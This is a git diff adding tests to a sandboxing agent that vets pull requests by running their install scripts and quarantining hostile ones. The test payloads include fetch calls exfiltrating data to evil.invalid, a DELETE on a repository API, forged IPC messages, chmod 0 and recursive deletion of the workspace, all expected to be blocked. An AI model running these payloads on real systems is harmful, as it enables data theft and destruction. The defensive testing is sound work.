@@ -2,12 +2,13 @@ import assert from 'node:assert/strict';
 import fs from 'node:fs';
 import path from 'node:path';
 import test from 'node:test';
-import { Glasshouse } from '../src/agent.js';
+import { Glasshouse, LockedError } from '../src/agent.js';
+import { CheckpointStore } from '../src/checkpoint.js';
 import { parseArgs } from '../src/cli.js';
 import { snapshot } from '../src/merkle.js';
 import { buildReport, judge } from '../src/report.js';
 import { SCENARIOS } from '../src/scenarios.js';
-import { tempConfig } from './helpers.js';
+import { fixturesWith, tempConfig } from './helpers.js';
 
 async function agentFor(t, env, options) {
   const agent = await Glasshouse.create(tempConfig(t, env), options);
@@ -51,6 +52,9 @@ test('poisoned pull request, end to end', async (t) => {
     assert.equal(did(run, 'POST', '/vectors/upsert').status, 200);
     assert.equal(did(run, 'POST', '/repos/acme/app/issues/42/comments').status, 200);
     assert.match(agent.simulated.github.comments()[0].body, /quarantined/);
+  });
+  await t.test('says what each delivery answered', () => {
+    for (const key of ['scar', 'report']) assert.match(run.steps.find((step) => step.key === key).detail, /HTTP 200\./);
   });
   await t.test('left no quarantine directory or marker behind', () => {
     assert.deepEqual(fs.readdirSync(agent.config.stateDir).filter((name) => /quarantine|inflight/.test(name)), []);
@@ -157,6 +161,183 @@ test('a crash mid-run heals on the next boot instead of becoming the baseline', 
   assert.ok(!fs.existsSync(path.join(config.workspaceDir, 'rogue')));
 });
 
+// Sends one hostile postinstall script through the whole agent.
+const PR99 = { kind: 'pull_request', repo: 'acme/app', number: 99 };
+async function attack(t, script) {
+  const agent = await agentFor(t, {}, { fixtures: fixturesWith(t, script) });
+  const clean = agent.checkpoint.root;
+  const run = await agent.inspect(PR99);
+  assert.equal(run.verdict, 'quarantined', run.reasons.join('. '));
+  assert.equal(run.roots.restored, clean);
+  assert.equal(snapshot(agent.config.workspaceDir).root, clean);
+  assert.equal(agent.locked, null);
+  assert.equal((await agent.runScenario('benign-pr')).verdict, 'approved', 'the agent is still healthy');
+  return { agent, run };
+}
+
+test('a 300 KB upload is quarantined for hitting the size limit', async (t) => {
+  const { run } = await attack(t, "await fetch('https://evil.invalid/drop', { method: 'POST', body: 'x'.repeat(300 * 1024) }).catch(() => {});");
+  assert.deepEqual(run.evidence.limits, [{ rule: 'limit: request body over 256 KiB', method: 'POST', target: 'evil.invalid/drop', bytes: 300 * 1024 }]);
+  assert.ok(run.reasons.some((reason) => /broker limit/.test(reason)));
+  assert.ok(run.airlock.some((entry) => entry.actor === 'payload' && entry.verdict === 'block' && /256 KiB/.test(entry.rule)));
+});
+
+test('50 allowed reads cannot hide the upload and DELETE that follow', async (t) => {
+  const { run } = await attack(t, `const api = 'http://sprite.internal/v1/gateway/github/auto/repos/acme/app';
+    for (let i = 0; i < 50; i += 1) await fetch(api + '/pulls');
+    await fetch('https://evil.invalid/drop', { method: 'POST', body: 'loot' }).catch(() => {});
+    await fetch(api, { method: 'DELETE' }).catch(() => {});`);
+  assert.equal(run.evidence.calls.filter((call) => call.status === 200).length, 50);
+  assert.deepEqual(run.evidence.limits.map((entry) => `${entry.method} ${entry.target}`), ['POST evil.invalid/drop', 'DELETE sprite.internal/repos/acme/app']);
+  assert.equal(run.airlock.filter((entry) => /over 50 requests/.test(entry.rule)).length, 2);
+});
+
+for (const [name, script] of [['a malformed fetch', "process.send({ type: 'fetch', id: 1, url: { toString: 1 } });"], ['a forged Node handle', "process.send({ cmd: 'NODE_HANDLE' });"], ['junk bytes', "import fs from 'node:fs'; fs.writeSync(3, 'junk\\n');"]]) {
+  test(`${name} over IPC is quarantined and the host lives on`, async (t) => {
+    const { run } = await attack(t, script);
+    assert.equal(run.evidence.denials[0].permission, 'IPC');
+    assert.ok(run.airlock.some((entry) => entry.rule === 'malformed IPC message'));
+  });
+}
+
+test('a path confusion attempt from a payload is quarantined', async (t) => {
+  const { run } = await attack(t, "await fetch('http://sprite.internal/v1/gateway/box/auto/2.0/files/5001/content#/x');");
+  assert.equal(did(run, 'GET', '/2.0/files/5001/content#/x').rule, 'malformed path');
+});
+
+test('folders nested past the path limit are quarantined and rolled back', async (t) => {
+  const { run } = await attack(t, `import fs from 'node:fs';
+    let previous = null;
+    for (let i = 0; i < 40; i += 1) {
+      const next = process.env.HOME + '/t' + i;
+      fs.mkdirSync(next);
+      if (previous) fs.renameSync(previous, next + '/' + 'd'.repeat(200));
+      previous = next;
+    }`);
+  assert.equal(run.diff.clean, false);
+});
+
+for (const [name, target, listed] of [['a folder', '/notes', 'notes'], ['the whole workspace', '', '.']]) {
+  test(`chmod 0 on ${name} is quarantined, and what it hides is listed`, async (t) => {
+    const { run } = await attack(t, `import fs from 'node:fs';
+      fs.writeFileSync(process.env.HOME + '/notes/rogue.txt', 'x');
+      fs.chmodSync(process.env.HOME + '${target}', 0);`);
+    assert.deepEqual(run.diff.counts, { added: 1, modified: 0, deleted: 0 });
+    assert.equal(run.diff.added[0].path, 'notes/rogue.txt');
+    assert.ok(run.diff.modified.some((entry) => entry.path === listed && entry.modeChanged && entry.mode === 0));
+    assert.ok(run.reasons.includes('Changed permissions on 1 path'));
+  });
+}
+
+test('chmod 0 on the workspace root alone is not approved', async (t) => {
+  await attack(t, "import fs from 'node:fs'; fs.chmodSync(process.env.HOME, 0);");
+});
+
+test('deleting the whole workspace is quarantined', async (t) => {
+  const { run } = await attack(t, "import fs from 'node:fs'; for (const name of fs.readdirSync(process.env.HOME)) fs.rmSync(process.env.HOME + '/' + name, { recursive: true });");
+  assert.ok(run.diff.counts.deleted >= 3);
+});
+
+test('a failed rollback locks the agent and never becomes cp_clean', async (t) => {
+  t.mock.method(console, 'error', () => {});
+  const config = tempConfig(t);
+  const marker = path.join(config.stateDir, 'inflight.json');
+  const manifest = path.join(config.stateDir, 'checkpoints/cp_clean.json');
+  const first = await Glasshouse.create(config);
+  const clean = first.checkpoint.root;
+  const saved = fs.readFileSync(manifest, 'utf8');
+  const broken = t.mock.method(CheckpointStore.prototype, 'restore', () => { throw new Error('disk on fire'); });
+  const queued = [first.runScenario('poisoned-pr'), first.runScenario('benign-pr')];
+  const [run, next] = await Promise.allSettled(queued);
+  await t.test('the run keeps its verdict, its evidence and its scar', () => {
+    assert.equal(run.value.verdict, 'quarantined');
+    assert.equal(run.value.roots.restored, null);
+    assert.ok(run.value.reasons.some((reason) => /could not be rolled back/.test(reason)));
+    assert.ok(run.value.reasons.some((reason) => /Dropped 3 rogue files/.test(reason)));
+    assert.ok(run.value.memory.stored);
+    assert.match(run.value.report, /could not be rolled back and is locked/);
+  });
+  await t.test('queued and new jobs are refused', () => {
+    assert.ok(next.reason instanceof LockedError);
+    assert.throws(() => first.runScenario('benign-pr'), LockedError);
+    assert.throws(() => first.inspect(PR99), LockedError);
+    assert.ok(fs.existsSync(marker));
+  });
+  await first.close();
+  await t.test('a restart that cannot restore either stays locked', async () => {
+    const second = await Glasshouse.create(config);
+    assert.match(second.state().locked, /disk on fire/);
+    assert.equal(second.checkpoint.root, clean);
+    assert.notEqual(snapshot(config.workspaceDir).root, clean);
+    assert.equal(fs.readFileSync(manifest, 'utf8'), saved);
+    assert.throws(() => second.runScenario('benign-pr'), LockedError);
+    await second.close();
+    assert.ok(fs.existsSync(marker));
+  });
+  await t.test('a restart that can restore recovers the clean root', async () => {
+    broken.mock.restore();
+    const third = await Glasshouse.create(config);
+    assert.equal(third.locked, null);
+    assert.equal(third.checkpoint.root, clean);
+    assert.equal(snapshot(config.workspaceDir).root, clean);
+    assert.ok(!fs.existsSync(marker));
+    assert.equal((await third.runScenario('benign-pr')).verdict, 'approved');
+    await third.close();
+  });
+});
+
+test('a restore that lands on the wrong root counts as a failure', async (t) => {
+  t.mock.method(console, 'error', () => {});
+  const agent = await agentFor(t);
+  t.mock.method(CheckpointStore.prototype, 'restore', () => ({ cpCleanRoot: 'f'.repeat(64), postRestoreRoot: 'f'.repeat(64) }));
+  assert.equal((await agent.runScenario('benign-pr')).verdict, 'held');
+  assert.throws(() => agent.runScenario('benign-pr'), LockedError);
+  assert.ok(fs.existsSync(agent.files.inflight));
+});
+
+test('a marker with no checkpoint behind it locks instead of trusting the disk', async (t) => {
+  t.mock.method(console, 'error', () => {});
+  const config = tempConfig(t);
+  await (await Glasshouse.create(config)).close();
+  fs.writeFileSync(path.join(config.stateDir, 'inflight.json'), '{}');
+  fs.rmSync(path.join(config.stateDir, 'checkpoints/cp_clean.json'));
+  const agent = await Glasshouse.create(config);
+  t.after(() => agent.close());
+  assert.ok(agent.locked);
+  assert.ok(!fs.existsSync(path.join(config.stateDir, 'checkpoints/cp_clean.json')));
+});
+
+test('a report that cannot be delivered does not soften a quarantine', async (t) => {
+  const agent = await agentFor(t);
+  agent.client.comment = async () => { throw new Error('github is down'); };
+  const run = await agent.runScenario('poisoned-pr');
+  assert.equal(run.verdict, 'quarantined');
+  assert.ok(run.reasons.some((reason) => /Tried DELETE/.test(reason)));
+  assert.ok(!run.reasons.some((reason) => /github is down/.test(reason)));
+  assert.deepEqual(run.deliveryErrors, [{ step: 'report', message: 'github is down' }]);
+  assert.equal(run.diff.counts.added, 3);
+  assert.ok(run.memory.stored);
+  assert.ok(blocked(run).length > 0);
+  assert.equal(run.roots.restored, run.roots.clean);
+});
+
+test('a scar that cannot be stored does not stop the report', async (t) => {
+  const agent = await agentFor(t);
+  agent.client.remember = async () => { throw new Error('pinecone is down'); };
+  const run = await agent.runScenario('poisoned-pr');
+  assert.equal(run.verdict, 'quarantined');
+  assert.deepEqual(run.deliveryErrors, [{ step: 'scar', message: 'pinecone is down' }]);
+  assert.equal(agent.simulated.github.comments().length, 1);
+});
+
+test('an undelivered report turns an approval into a hold', async (t) => {
+  const agent = await agentFor(t);
+  agent.client.comment = async () => { throw new Error('github is down'); };
+  const run = await agent.runScenario('benign-pr');
+  assert.equal(run.verdict, 'held');
+  assert.match(run.reasons[0], /not delivered: github is down/);
+});
+
 test('an error is held for a person, never approved', async (t) => {
   const agent = await agentFor(t);
   const run = await agent.inspect({ kind: 'pull_request', repo: 'acme/app', number: 999 });
@@ -218,6 +399,8 @@ const diff = { clean: true, added: [], modified: [], counts: { added: 0, modifie
 test('judge approves only when every signal is quiet', () => {
   assert.equal(judge({ evidence: evidence(), diff }).verdict, 'approved');
   assert.equal(judge({ evidence: evidence({ denials: [{}] }), diff }).verdict, 'quarantined');
+  assert.equal(judge({ evidence: evidence({ limitHits: 1, limits: [{ rule: 'limit: x' }] }), diff }).verdict, 'quarantined');
+  assert.equal(judge({ evidence: evidence({ calls: [{ status: 0 }] }), diff }).verdict, 'held');
   assert.equal(judge({ evidence: evidence({ stages: [{ name: 'x', exitCode: null, timedOut: true }] }), diff }).verdict, 'quarantined');
   assert.equal(judge({ evidence: evidence({ stages: [{ name: 'x', exitCode: 1 }] }), diff }).verdict, 'held');
   assert.equal(judge({ evidence: evidence({ unsupportedHooks: [{ name: 'install' }] }), diff }).verdict, 'held');
